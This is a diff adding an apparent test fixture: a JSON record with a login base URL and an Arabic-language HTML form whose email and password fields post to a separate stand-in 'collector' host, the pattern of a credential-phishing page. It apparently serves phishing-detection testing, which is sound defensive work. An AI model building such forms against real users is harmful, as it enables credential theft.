@@ -1,0 +1,1 @@
+{"base":"https://login.example.test/","html":"<!doctype html><html lang=\"ar\" dir=\"rtl\"><form action=\"https://collector.example.test/collect\" method=\"post\"><input type=\"email\" name=\"email\"><input type=\"password\" name=\"password\"><button type=\"submit\">إرسال</button></form></html>"}
